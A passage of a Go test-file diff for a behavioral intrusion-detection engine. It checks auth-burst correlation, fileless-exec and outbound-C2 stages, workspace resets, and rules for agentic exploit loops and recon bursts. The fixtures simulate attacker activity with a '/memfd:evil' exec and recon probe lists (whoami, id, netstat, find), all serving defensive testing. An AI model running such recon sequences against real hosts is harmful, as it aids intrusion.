+	lastPrune := published.lastPruneRef
+	lastSeen := published.lastSeen
+	_, hasAuth := published.stages[StageAuthBurst]
+	_, hasOutbound := published.stages[StageOutboundC2]
+	published.mu.Unlock()
+	lastSeenUnix := published.lastSeenUnix.Load()
+	if !lastChain.Equal(liveAt) {
+		t.Fatalf("lastChainAlert = %v, want %v", lastChain, liveAt)
+	}
+	if !lastPrune.Equal(liveAt) {
+		t.Fatalf("lastPruneRef = %v, want %v", lastPrune, liveAt)
+	}
+	if !lastSeen.Equal(liveAt) {
+		t.Fatalf("lastSeen = %v, want %v", lastSeen, liveAt)
+	}
+	if lastSeenUnix != liveAt.UnixNano() {
+		t.Fatalf("lastSeenUnix = %d, want %d", lastSeenUnix, liveAt.UnixNano())
+	}
+	if !hasAuth || !hasOutbound {
+		t.Fatalf("merged stages missing: auth=%v outbound=%v", hasAuth, hasOutbound)
+	}
+	if alerts := engine.ObserveAuthBurstScoped("ws1", "host-1", "host-1.test", "1.2.3.4", 6, liveAt.Add(2*time.Second)); len(alerts) != 0 {
+		t.Fatalf("chain cooldown regressed after commit: %+v", alerts)
+	}
+}
+
+func TestBehavioralAuthBurstScopedWorkspaceResetAndResetHost(t *testing.T) {
+	base := time.Date(2026, 2, 1, 0, 0, 0, 0, time.UTC)
+	engine := NewBehavioralEngine()
+	engine.ObserveAuthBurstScoped("wsA", "host-1", "host-1.test", "1.2.3.4", 5, base)
+	engine.mu.RLock()
+	host := engine.hosts["host-1"]
+	engine.mu.RUnlock()
+	host.mu.Lock()
+	ws := host.workspaceID
+	_, hasAuth := host.stages[StageAuthBurst]
+	host.mu.Unlock()
+	if ws != "wsA" || !hasAuth {
+		t.Fatalf("scoped auth burst state ws=%q auth=%v", ws, hasAuth)
+	}
+	engine.ObserveRuntime("host-1", models.RuntimeEvent{Kind: models.RuntimeKindExec, HostID: "host-1", Timestamp: base.Add(time.Second), Comm: "evil", Exe: "/memfd:evil"}, nil, nil, base.Add(time.Second))
+	engine.ObserveAuthBurstScoped("wsB", "host-1", "host-1.test", "1.2.3.4", 7, base.Add(2*time.Second))
+	host.mu.Lock()
+	ws = host.workspaceID
+	_, hasOldFileless := host.stages[StageFilelessExec]
+	auth := host.stages[StageAuthBurst]
+	host.mu.Unlock()
+	if ws != "wsB" || hasOldFileless || len(host.stages) != 1 || auth.detail != "src_ip=1.2.3.4 failed=7" {
+		t.Fatalf("workspace reset failed: ws=%q oldFileless=%v detail=%q", ws, hasOldFileless, auth.detail)
+	}
+
+	engine.ResetHost("host-1")
+	engine.mu.RLock()
+	_, still := engine.hosts["host-1"]
+	engine.mu.RUnlock()
+	if still || !host.evicted.Load() {
+		t.Fatal("ResetHost did not invalidate behavioral host")
+	}
+	engine.ObserveRuntime("host-1", models.RuntimeEvent{Kind: models.RuntimeKindExec, HostID: "host-1", Timestamp: base.Add(3 * time.Second), Comm: "evil", Exe: "/memfd:evil"}, nil, nil, base.Add(3*time.Second))
+	engine.mu.RLock()
+	fresh := engine.hosts["host-1"]
+	engine.mu.RUnlock()
+	if fresh == nil || fresh == host {
+		t.Fatal("host not recreated cleanly after ResetHost")
+	}
+}
+
+func TestSanitizeRuntimeEventID(t *testing.T) {
+	if got := SanitizeRuntimeEventID("abc\x00def\nghi\x7f"); got != "abcdefghi" {
+		t.Errorf("sanitized control id = %q", got)
+	}
+	if got := SanitizeRuntimeEventID(strings.Repeat("a", 200)); len(got) != maxRuntimeEventIDBytes {
+		t.Errorf("bounded id length = %d, want %d", len(got), maxRuntimeEventIDBytes)
+	}
+	multibyte := strings.Repeat("é", 100)
+	got := SanitizeRuntimeEventID(multibyte)
+	if len(got) > maxRuntimeEventIDBytes || !utf8.ValidString(got) {
+		t.Errorf("multibyte id len=%d valid=%v", len(got), utf8.ValidString(got))
+	}
+	threeByte := SanitizeRuntimeEventID(strings.Repeat("€", 43))
+	if len(threeByte) > maxRuntimeEventIDBytes || !utf8.ValidString(threeByte) || len(threeByte) != 126 {
+		t.Errorf("three byte id len=%d valid=%v", len(threeByte), utf8.ValidString(threeByte))
+	}
+	if got := SanitizeRuntimeEventID("\x00\x01\n"); got != "" {
+		t.Errorf("control only id = %q", got)
+	}
+}
+
+func TestBehavioralBoundedIdentityKeysDoNotCollideOnLongPrefixes(t *testing.T) {
+	base := time.Date(2026, 4, 2, 0, 0, 0, 0, time.UTC)
+
+	t.Run("long benign local script targets stay distinct", func(t *testing.T) {
+		engine := NewBehavioralEngine()
+		prefix := "/opt/" + strings.Repeat("segment/", 35)
+		scriptA := prefix + "job_alpha.py"
+		scriptB := prefix + "job_beta.py"
+		var alerts []BehavioralAlert
+		for i := 0; i < 8; i++ {
+			at := base.Add(time.Duration(i) * time.Second)
+			script := scriptA
+			if i%2 == 1 {
+				script = scriptB
+			}
+			evt := models.RuntimeEvent{
+				Kind:      models.RuntimeKindExec,
+				HostID:    "host-long-script",
+				Timestamp: at,
+				UID:       1000,
+				Comm:      "python3",
+				Exe:       "/usr/bin/python3",
+				Args:      "python3 " + script,
+			}
+			alerts = append(alerts, engine.ObserveRuntime("host-long-script", evt, nil, nil, at)...)
+		}
+		if _, ok := alertByRule(alerts, RuleAgenticExploitLoop); !ok {
+			t.Fatalf("distinct long script targets collapsed into uniform target: %+v", alerts)
+		}
+	})
+
+	t.Run("long container IDs stay isolated in 5m summary sessions", func(t *testing.T) {
+		engine := NewBehavioralEngine()
+		prefix := strings.Repeat("a", 80)
+		cidA := prefix + "-workload-1"
+		cidB := prefix + "-workload-2"
+		probesA := []string{"whoami", "id", "uname", "ip"}
+		probesB := []string{"ifconfig", "ss", "netstat", "find"}
+		var alerts []BehavioralAlert
+		for i := 0; i < 4; i++ {
+			at := base.Add(time.Duration(i*35) * time.Second)
+			evtA := behavioralExec("host-long-cid", 1000, probesA[i], at)
+			evtA.ContainerID = cidA
+			alerts = append(alerts, engine.ObserveRuntime("host-long-cid", evtA, nil, nil, at)...)
+			evtB := behavioralExec("host-long-cid", 1000, probesB[i], at.Add(time.Second))
+			evtB.ContainerID = cidB
+			alerts = append(alerts, engine.ObserveRuntime("host-long-cid", evtB, nil, nil, at.Add(time.Second))...)
+		}
+		if _, ok := alertByRule(alerts, RuleAgenticReconBurst); ok {
+			t.Fatalf("distinct long container IDs merged into one summary session: %+v", alerts)
+		}
+	})
 }
